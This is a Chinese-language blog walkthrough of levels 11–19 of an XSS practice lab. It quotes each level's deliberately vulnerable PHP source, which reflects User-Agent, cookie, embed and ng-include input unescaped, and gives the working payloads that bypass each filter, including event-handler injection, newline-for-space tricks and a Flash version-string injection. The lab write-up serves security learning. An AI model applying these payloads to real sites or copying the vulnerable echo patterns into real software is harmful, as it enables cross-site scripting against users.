+echo "&lt;h2 align=center&gt;没有找到和".htmlspecialchars($str)."相关的结果.&lt;/h2&gt;".'&lt;center&gt;
+&lt;form id=search&gt;
+&lt;input name="t_link"  value="'.'" type="hidden"&gt;
+&lt;input name="t_history"  value="'.'" type="hidden"&gt;
+&lt;input name="t_sort"  value="'.htmlspecialchars($str00).'" type="hidden"&gt;
+&lt;input name="t_ref"  value="'.$str33.'" type="hidden"&gt;
+&lt;/form&gt;
+&lt;/center&gt;';
+?&gt;
+&lt;center&gt;&lt;img src=level11.png&gt;&lt;/center&gt;
+&lt;?php 
+echo "&lt;h3 align=center&gt;payload的长度:".strlen($str)."&lt;/h3&gt;";
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<h3 class="wp-block-heading">Level 12</h3>
+<p class="wp-block-paragraph">看前端发现</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116190529758-2.png"><img alt="" class="wp-image-241" data-original="/wp-content/uploads/2025/01/image-20250116190529758-2.png" decoding="async" height="83" loading="lazy" sizes="auto, (max-width: 765px) 100vw, 765px" src="/wp-content/uploads/2025/01/image-20250116190529758-2.png" width="765"/></div></figure>
+<p class="wp-block-paragraph">发现t_ua结合上题，即代表的是http中的ua头了(User-Agent)</p>
+<p class="wp-block-paragraph">直接进行抓包测试，试试原来的payload传上去</p>
+<pre class="wp-block-preformatted">"onclick=alert(1) type="text</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116192300261-1.png"><img alt="" class="wp-image-242" data-original="/wp-content/uploads/2025/01/image-20250116192300261-1.png" decoding="async" height="233" loading="lazy" sizes="auto, (max-width: 917px) 100vw, 917px" src="/wp-content/uploads/2025/01/image-20250116192300261-1.png" width="917"/></div></figure>
+<p class="wp-block-paragraph">发现也过了</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116191706998-2.png"><img alt="" class="wp-image-243" data-original="/wp-content/uploads/2025/01/image-20250116191706998-2.png" decoding="async" height="398" loading="lazy" sizes="auto, (max-width: 655px) 100vw, 655px" src="/wp-content/uploads/2025/01/image-20250116191706998-2.png" width="655"/></div></figure>
+<p class="wp-block-paragraph">附上源码：</p>
+<pre class="wp-block-code"><code>&lt;!DOCTYPE html&gt;&lt;!--STATUS OK--&gt;&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！");
+ window.location.href="level13.php?keyword=good job!"; 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level12&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level12&lt;/h1&gt;
+&lt;?php 
+ini_set("display_errors", 0);
+$str = $_GET["keyword"];
+$str00 = $_GET["t_sort"];
+$str11=$_SERVER['HTTP_USER_AGENT'];
+$str22=str_replace("&gt;","",$str11);
+$str33=str_replace("&lt;","",$str22);
+echo "&lt;h2 align=center&gt;没有找到和".htmlspecialchars($str)."相关的结果.&lt;/h2&gt;".'&lt;center&gt;
+&lt;form id=search&gt;
+&lt;input name="t_link"  value="'.'" type="hidden"&gt;
+&lt;input name="t_history"  value="'.'" type="hidden"&gt;
+&lt;input name="t_sort"  value="'.htmlspecialchars($str00).'" type="hidden"&gt;
+&lt;input name="t_ua"  value="'.$str33.'" type="hidden"&gt;
+&lt;/form&gt;
+&lt;/center&gt;';
+?&gt;
+&lt;center&gt;&lt;img src=level12.png&gt;&lt;/center&gt;
+&lt;?php 
+echo "&lt;h3 align=center&gt;payload的长度:".strlen($str)."&lt;/h3&gt;";
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">看前端发现</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116192333080-1.png"><img alt="" class="wp-image-244" data-original="/wp-content/uploads/2025/01/image-20250116192333080-1.png" decoding="async" height="96" loading="lazy" src="/wp-content/uploads/2025/01/image-20250116192333080-1.png" width="292"/></div></figure>
+<p class="wp-block-paragraph">看到cook，自动想到cookie</p>
+<p class="wp-block-paragraph">直接抓包尝试</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116193122262-1.png"><img alt="" class="wp-image-245" data-original="/wp-content/uploads/2025/01/image-20250116193122262-1.png" decoding="async" height="204" loading="lazy" sizes="auto, (max-width: 984px) 100vw, 984px" src="/wp-content/uploads/2025/01/image-20250116193122262-1.png" width="984"/></div></figure>
+<p class="wp-block-paragraph">再次通过</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116193150082-1.png"><img alt="" class="wp-image-246" data-original="/wp-content/uploads/2025/01/image-20250116193150082-1.png" decoding="async" height="290" loading="lazy" sizes="auto, (max-width: 461px) 100vw, 461px" src="/wp-content/uploads/2025/01/image-20250116193150082-1.png" width="461"/></div></figure>
+<p class="wp-block-paragraph">附上源码：</p>
+<p class="wp-block-paragraph">&lt;!DOCTYPE html&gt;&lt;!–STATUS OK–&gt;&lt;html&gt;</p>
+<p class="wp-block-paragraph">&lt;head&gt;</p>
+<p class="wp-block-paragraph">&lt;meta http-equiv=”content-type” content=”text/html;charset=utf-8″&gt;</p>
+<p class="wp-block-paragraph">&lt;script&gt;</p>
+<p class="wp-block-paragraph">window.alert = function()  </p>
+<p class="wp-block-paragraph">{    </p>
+<p class="wp-block-paragraph">confirm(“完成的不错！”);</p>
+<p class="wp-block-paragraph"> window.location.href=”level14.php”;</p>
+<p class="wp-block-paragraph">}</p>
+<p class="wp-block-paragraph">&lt;/script&gt;</p>
+<p class="wp-block-paragraph">&lt;title&gt;欢迎来到level13&lt;/title&gt;</p>
+<p class="wp-block-paragraph">&lt;/head&gt;</p>
+<p class="wp-block-paragraph">&lt;body&gt;</p>
+<p class="wp-block-paragraph">&lt;h1 align=center&gt;欢迎来到level13&lt;/h1&gt;</p>
+<p class="wp-block-paragraph">&lt;?php</p>
+<p class="wp-block-paragraph">setcookie(“user”, “call me maybe?”, time()+3600);</p>
+<p class="wp-block-paragraph">ini_set(“display_errors”, 0);</p>
+<p class="wp-block-paragraph">$str = $_GET[“keyword”];</p>
+<p class="wp-block-paragraph">$str00 = $_GET[“t_sort”];</p>
+<p class="wp-block-paragraph">$str11=$_COOKIE[“user”];</p>
+<p class="wp-block-paragraph">$str22=str_replace(“&gt;”,””,$str11);</p>
+<p class="wp-block-paragraph">$str33=str_replace(“&lt;“,””,$str22);</p>
+<p class="wp-block-paragraph">echo “&lt;h2 align=center&gt;没有找到和”.htmlspecialchars($str).”相关的结果.&lt;/h2&gt;”.'&lt;center&gt;</p>
+<p class="wp-block-paragraph">&lt;form id=search&gt;</p>
+<p class="wp-block-paragraph">&lt;input name=”t_link”  value=”‘.'” type=”hidden”&gt;</p>
+<p class="wp-block-paragraph">&lt;input name=”t_history”  value=”‘.'” type=”hidden”&gt;</p>
+<p class="wp-block-paragraph">&lt;input name=”t_sort”  value=”‘.htmlspecialchars($str00).'” type=”hidden”&gt;</p>
+<p class="wp-block-paragraph">&lt;input name=”t_cook”  value=”‘.$str33.'” type=”hidden”&gt;</p>
+<p class="wp-block-paragraph">&lt;/form&gt;</p>
+<p class="wp-block-paragraph">&lt;/center&gt;’;</p>
+<p class="wp-block-paragraph">?&gt;</p>
+<p class="wp-block-paragraph">&lt;center&gt;&lt;img src=level13.png&gt;&lt;/center&gt;</p>
+<p class="wp-block-paragraph">&lt;?php</p>
+<p class="wp-block-paragraph">echo “&lt;h3 align=center&gt;payload的长度:”.strlen($str).”&lt;/h3&gt;”;</p>
+<p class="wp-block-paragraph">?&gt;</p>
+<p class="wp-block-paragraph">&lt;/body&gt;</p>
+<p class="wp-block-paragraph">&lt;/html&gt;</p>
+<h3 class="wp-block-heading">Level 14</h3>
+<p class="wp-block-paragraph">进来发现十四题变样了</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116193329187-1.png"><img alt="" class="wp-image-247" data-original="/wp-content/uploads/2025/01/image-20250116193329187-1.png" decoding="async" height="542" loading="lazy" sizes="auto, (max-width: 877px) 100vw, 877px" src="/wp-content/uploads/2025/01/image-20250116193329187-1.png" width="877"/></div></figure>
+<p class="wp-block-paragraph">查看前端，发现src属性</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116193507451-1.png"><img alt="" class="wp-image-248" data-original="/wp-content/uploads/2025/01/image-20250116193507451-1.png" decoding="async" height="146" loading="lazy" sizes="auto, (max-width: 809px) 100vw, 809px" src="/wp-content/uploads/2025/01/image-20250116193507451-1.png" width="809"/></div></figure>
+<p class="wp-block-paragraph">跳转网站，发现进去啥都没有，去查了发现网址失效了</p>
+<p class="wp-block-paragraph">附上源码吧：</p>
+<pre class="wp-block-code"><code>&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;title&gt;欢迎来到level14&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level14&lt;/h1&gt;
+&lt;center&gt;&lt;iframe name="leftframe" marginwidth=10 marginheight=10 src="http://www.exifviewer.org/" frameborder=no width="80%" scrolling="no" height=80%&gt;&lt;/iframe&gt;&lt;/center&gt;&lt;center&gt;这关成功后不会自动跳转。成功者&lt;a href=/xss/level15.php?src=1.gif&gt;点我进level15&lt;/a&gt;&lt;/center&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">如果要看这题去看其他人做的吧</p>
+<h3 class="wp-block-heading">Level 15</h3>
+<p class="wp-block-paragraph">看前端发现是img标签，利用了src属性</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116194212446-1.png"><img alt="" class="wp-image-249" data-original="/wp-content/uploads/2025/01/image-20250116194212446-1.png" decoding="async" height="92" loading="lazy" sizes="auto, (max-width: 373px) 100vw, 373px" src="/wp-content/uploads/2025/01/image-20250116194212446-1.png" width="373"/></div></figure>
+<p class="wp-block-paragraph">注释中nginclude查了一下发现是，当HTML代码过于复杂时，可以将部分代码打包成独立文件，在使用nginclude来引用这个独立的HTML文件。</p>
+<p class="wp-block-paragraph">nginclude指令用于包含外部的 HTML 文件，包含的内容将作为指定元素的子节点，nginclude 属性的值可以是一个表达式，返回一个文件名，默认情况下，包含的文件需要包含在同一个域名下。</p>
+<p class="wp-block-paragraph">利用ngincludde指令，感觉可以去包含其他关卡（以第一关为例）</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116194714286-1.png"><img alt="" class="wp-image-250" data-original="/wp-content/uploads/2025/01/image-20250116194714286-1.png" decoding="async" height="693" loading="lazy" sizes="auto, (max-width: 810px) 100vw, 810px" src="/wp-content/uploads/2025/01/image-20250116194714286-1.png" width="810"/></div></figure>
+<p class="wp-block-paragraph">成功了，payload如下：</p>
+<pre class="wp-block-preformatted">?src='level1.php'</pre>
+<p class="wp-block-paragraph">进入后简单测试发现进行了实体转义，但是&lt;&gt;可以使用，所以可以包含第一关的参数使用标签达到弹窗的目的，但是试了&lt;script&gt;发现行不通，应该是不能包含直接弹窗的标签，这里选择用&lt;img&gt;标签进行手动弹窗，payload如下：</p>
+<pre class="wp-block-preformatted">?src='level1.php?name=&lt;img src=1 onclick=alert()&gt;'</pre>
+<p class="wp-block-paragraph">成功（这里用其他标签也可以&lt;a&gt;,&lt;input&gt;,&lt;p&gt;应该都可以）</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116195648278-1.png"><img alt="" class="wp-image-251" data-original="/wp-content/uploads/2025/01/image-20250116195648278-1.png" decoding="async" height="295" loading="lazy" sizes="auto, (max-width: 530px) 100vw, 530px" src="/wp-content/uploads/2025/01/image-20250116195648278-1.png" width="530"/></div></figure>
+<p class="wp-block-paragraph">附上源码：</p>
+<pre class="wp-block-code"><code>&lt;html ng-app&gt;
+&lt;head&gt;
+        &lt;meta charset="utf-8"&gt;
+        &lt;script src="angular.min.js"&gt;&lt;/script&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！");
+ window.location.href="level16.php?keyword=test"; 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level15&lt;/title&gt;
+&lt;/head&gt;
+&lt;h1 align=center&gt;欢迎来到第15关，自己想个办法走出去吧！&lt;/h1&gt;
+&lt;p align=center&gt;&lt;img src=level15.png&gt;&lt;/p&gt;
+&lt;?php 
+ini_set("display_errors", 0);
+$str = $_GET["src"];
+echo '&lt;body&gt;&lt;span class="ng-include:'.htmlspecialchars($str).'"&gt;&lt;/span&gt;&lt;/body&gt;';
+?&gt;</code></pre>
+<h3 class="wp-block-heading">Level 16</h3>
+<p class="wp-block-paragraph">先简单测试一下，发现过滤了script，测试关键字</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116200223428-2.png"><img alt="" class="wp-image-252" data-original="/wp-content/uploads/2025/01/image-20250116200223428-2.png" decoding="async" height="203" loading="lazy" sizes="auto, (max-width: 663px) 100vw, 663px" src="/wp-content/uploads/2025/01/image-20250116200223428-2.png" width="663"/></div></figure>
+<p class="wp-block-paragraph">附上源码：</p>
+<pre class="wp-block-code"><code>&lt;!DOCTYPE html&gt;&lt;!--STATUS OK--&gt;&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！");
+ window.location.href="level17.php?arg01=a&amp;arg02=b"; 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level16&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level16&lt;/h1&gt;
+&lt;?php 
+ini_set("display_errors", 0);
+$str = strtolower($_GET["keyword"]);
+$str2=str_replace("script","&amp;nbsp;",$str);
+$str3=str_replace(" ","&amp;nbsp;",$str2);
+$str4=str_replace("/","&amp;nbsp;",$str3);
+$str5=str_replace("	","&amp;nbsp;",$str4);
+echo "&lt;center&gt;".$str5."&lt;/center&gt;";
+?&gt;
+&lt;center&gt;&lt;img src=level16.png&gt;&lt;/center&gt;
+&lt;?php 
+echo "&lt;h3 align=center&gt;payload的长度:".strlen($str5)."&lt;/h3&gt;";
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">可以看出，还过滤了/和空格，直接用%0d，%0a替代即可</p>
+<p class="wp-block-paragraph">构造payload：</p>
+<pre class="wp-block-preformatted">?keyword=&lt;img%0asrc=1%0aonclick=alert()&gt;</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116200545164-1.png"><img alt="" class="wp-image-253" data-original="/wp-content/uploads/2025/01/image-20250116200545164-1.png" decoding="async" height="281" loading="lazy" sizes="auto, (max-width: 508px) 100vw, 508px" src="/wp-content/uploads/2025/01/image-20250116200545164-1.png" width="508"/></div></figure>
+<h3 class="wp-block-heading">Level 17</h3>
+<p class="wp-block-paragraph">直接看源码：</p>
+<pre class="wp-block-code"><code>&lt;!DOCTYPE html&gt;&lt;!--STATUS OK--&gt;&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！"); 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level17&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level17&lt;/h1&gt;
+&lt;?php
+ini_set("display_errors", 0);
+echo "&lt;embed src=xsf01.swf?".htmlspecialchars($_GET["arg01"])."=".htmlspecialchars($_GET["arg02"])." width=100% heigth=100%&gt;";
+?&gt;
+&lt;h2 align=center&gt;成功后，&lt;a href=level18.php?arg01=a&amp;arg02=b&gt;点我进入下一关&lt;/a&gt;&lt;/h2&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">发现有两个参数，且会相互拼接起来，怎么都没有头绪，仔细看他们俩在中，查资料</p>
+<p class="wp-block-paragraph"><code>&lt;embed&gt;</code> 是 HTML 中的一个元素，用于在网页中嵌入外部内容，例如多媒体文件（如音频、视频、Flash 动画等）、插件或其他可嵌入的内容。它允许网页开发者将外部资源集成到页面中，丰富页面的展示效果和功能。</p>
+<p class="wp-block-paragraph">且src是其必须的属性，所以可以利用这个生成恶意代码（做了尖括号过滤）用on事件</p>
+<p class="wp-block-paragraph">构造payload：</p>
+<pre class="wp-block-preformatted">?arg01=a&amp;arg02=b οnmοuseοver=alert(1)</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116201439838-1.png"><img alt="" class="wp-image-254" data-original="/wp-content/uploads/2025/01/image-20250116201439838-1.png" decoding="async" height="492" loading="lazy" sizes="auto, (max-width: 663px) 100vw, 663px" src="/wp-content/uploads/2025/01/image-20250116201439838-1.png" width="663"/></div></figure>
+<p class="wp-block-paragraph">但是不知道为啥显示不支持此插件，后面查发现不支持flash，不然会显示，之后鼠标放到上面就可以过</p>
+<p class="wp-block-paragraph">，这样也可以算成功了</p>
+<p class="wp-block-paragraph">这边突然想到另一个on事件，利用onmouseout试试，payload：</p>
+<pre class="wp-block-preformatted">?arg01=a&amp;arg02=b onmouseout=alert(1)</pre>
+<p class="wp-block-paragraph">嘿，还真的成功显示出来了</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116201902567-2.png"><img alt="" class="wp-image-255" data-original="/wp-content/uploads/2025/01/image-20250116201902567-2.png" decoding="async" height="390" loading="lazy" sizes="auto, (max-width: 633px) 100vw, 633px" src="/wp-content/uploads/2025/01/image-20250116201902567-2.png" width="633"/></div></figure>
+<h3 class="wp-block-heading">Level 18</h3>
+<p class="wp-block-paragraph">上源码：</p>
+<pre class="wp-block-code"><code>&lt;!DOCTYPE html&gt;&lt;!--STATUS OK--&gt;&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！");
+ window.location.href="level19.php?arg01=a&amp;arg02=b"; 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level18&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level18&lt;/h1&gt;
+&lt;?php
+ini_set("display_errors", 0);
+echo "&lt;embed src=xsf02.swf?".htmlspecialchars($_GET["arg01"])."=".htmlspecialchars($_GET["arg02"])." width=100% heigth=100%&gt;";
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">感觉和17题没多大区别</p>
+<p class="wp-block-paragraph">试试上题的payload：</p>
+<pre class="wp-block-preformatted">?arg01=a&amp;arg02=b onmouseout=alert(1)</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116202117540-1.png"><img alt="" class="wp-image-256" data-original="/wp-content/uploads/2025/01/image-20250116202117540-1.png" decoding="async" height="503" loading="lazy" sizes="auto, (max-width: 722px) 100vw, 722px" src="/wp-content/uploads/2025/01/image-20250116202117540-1.png" width="722"/></div></figure>
+<h3 class="wp-block-heading">Level 19</h3>
+<p class="wp-block-paragraph">直接上源码：</p>
+<pre class="wp-block-code"><code>&lt;!DOCTYPE html&gt;&lt;!--STATUS OK--&gt;&lt;html&gt;
+&lt;head&gt;
+&lt;meta http-equiv="content-type" content="text/html;charset=utf-8"&gt;
+&lt;script&gt;
+window.alert = function()  
+{     
+confirm("完成的不错！");
+ window.location.href="level20.php?arg01=a&amp;arg02=b"; 
+}
+&lt;/script&gt;
+&lt;title&gt;欢迎来到level19&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1 align=center&gt;欢迎来到level19&lt;/h1&gt;
+&lt;?php
+ini_set("display_errors", 0);
+echo '&lt;embed src="xsf03.swf?'.htmlspecialchars($_GET["arg01"])."=".htmlspecialchars($_GET["arg02"]).'" width=100% heigth=100%&gt;';
+?&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p class="wp-block-paragraph">打开题目</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116223714673-1.png"><img alt="" class="wp-image-257" data-original="/wp-content/uploads/2025/01/image-20250116223714673-1.png" decoding="async" height="793" loading="lazy" sizes="auto, (max-width: 715px) 100vw, 715px" src="/wp-content/uploads/2025/01/image-20250116223714673-1.png" width="715"/></div></figure>
+<p class="wp-block-paragraph">看前端</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116223747502-1.png"><img alt="" class="wp-image-258" data-original="/wp-content/uploads/2025/01/image-20250116223747502-1.png" decoding="async" height="29" loading="lazy" src="/wp-content/uploads/2025/01/image-20250116223747502-1.png" width="165"/></div></figure>
+<p class="wp-block-paragraph">发现访问是还在传参，下载swf文件，读不了，考虑反编译，利用JPEXS工具</p>
+<p class="wp-block-paragraph">题目显示sifi.js文件未定义的，利用工具查看，找到sifr对应脚本位置</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116224133076-1.png"><img alt="" class="wp-image-259" data-original="/wp-content/uploads/2025/01/image-20250116224133076-1.png" decoding="async" height="682" loading="lazy" sizes="auto, (max-width: 992px) 100vw, 992px" src="/wp-content/uploads/2025/01/image-20250116224133076-1.png" width="992"/></div></figure>
+<p class="wp-block-paragraph">慢慢找到对应信息，movie（436）这一堆东西</p>
+<pre class="wp-block-preformatted">static var VERSION_WARNING = "Movie (436) is incompatible with sifr.js (%s). Use movie of %s.&lt;br&gt;&lt;strong&gt;Movie (436) is incompatible with sifr.js (%s). Use movie of %s.&lt;/strong&gt;&lt;br&gt;&lt;em&gt;Movie (436) is incompatible with sifr.js (%s). Use movie of %s.&lt;/em&gt;&lt;br&gt;&lt;strong&gt;&lt;em&gt;Movie (436) is incompatible with sifr.js (%s). Use movie of %s.&lt;/em&gt;&lt;/strong&gt;";</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116224219700-1.png"><img alt="" class="wp-image-260" data-original="/wp-content/uploads/2025/01/image-20250116224219700-1.png" decoding="async" height="51" loading="lazy" src="/wp-content/uploads/2025/01/image-20250116224219700-1.png" width="301"/></div></figure>
+<p class="wp-block-paragraph">其中</p>
+<p class="wp-block-paragraph">VERSION_WARNING`：变量名，用于存储一个警告信息字符串。</p>
+<p class="wp-block-paragraph"><code>%s</code>：是字符串格式化占位符，通常用于后续将某些具体的值替换进去。在这个例子中，可能是用来插入 <code>sifr.js</code> 的版本号和与之兼容的 <code>movie</code> 的版本号。</p>
+<p class="wp-block-paragraph">于是开始寻找后续的%s</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116224720003-1.png"><img alt="" class="wp-image-261" data-original="/wp-content/uploads/2025/01/image-20250116224720003-1.png" decoding="async" height="35" loading="lazy" src="/wp-content/uploads/2025/01/image-20250116224720003-1.png" width="299"/></div></figure>
+<pre class="wp-block-preformatted">_loc4_ = sIFR.VERSION_WARNING.split("%s").join(_root.version);</pre>
+<p class="wp-block-paragraph">解释:</p>
+<ul class="wp-block-list">
+<li>首先，创建了 <code>sIFR</code> 对象并定义了 <code>VERSION_WARNING</code> 属性，存储了一个包含 <code>%s</code> 占位符的警告信息。</li>
+<li>然后，创建了 <code>_root</code> 对象并定义了 <code>version</code> 属性，存储了一个版本号。</li>
+<li>接着，使用 <code>split("%s")</code> 方法将 <code>sIFR.VERSION_WARNING</code> 按照 <code>%s</code> 分割成数组。</li>
+<li>最后，使用 <code>join(_root.version)</code> 方法将数组元素使用 <code>_root.version</code> 作为分隔符拼接起来，存储在 <code>_loc4_</code> 变量中，并打印输出。</li>
+</ul>
+<p class="wp-block-paragraph">这样就可知，页面的报错的内容可以通过_root.version控制，所以去看如何可控.</p>
+<p class="wp-block-paragraph">猜测key就是version，然后根据拼接可以尝试看看，输入尝试：</p>
+<pre class="wp-block-preformatted">?arg01=version&amp;arg02=111</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116230645238-1-1024x531.png"><img alt="" class="wp-image-262" data-original="/wp-content/uploads/2025/01/image-20250116230645238-1-1024x531.png" decoding="async" height="531" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/01/image-20250116230645238-1-1024x531.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">拼接正好回显到页面上</p>
+<p class="wp-block-paragraph">于是进行xss注入即可，尝试使用&lt;script&gt;点击没有反应，于是想到利用&lt;a&gt;标签，构造payload：</p>
+<pre class="wp-block-preformatted"> ?arg01=version&amp;arg02=&lt;a href='javascript:alert()'&gt;Test&lt;/a&gt;</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/01/image-20250116231006133-1-1024x555.png"><img alt="" class="wp-image-263" data-original="/wp-content/uploads/2025/01/image-20250116231006133-1-1024x555.png" decoding="async" height="555" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/01/image-20250116231006133-1-1024x555.png" width="1024"/></div></figure>
+<h3 class="wp-block-heading">Level 20</h3>
+<p class="wp-block-paragraph">还在肝~~~~</p>
+<p class="wp-block-paragraph"></p>
+
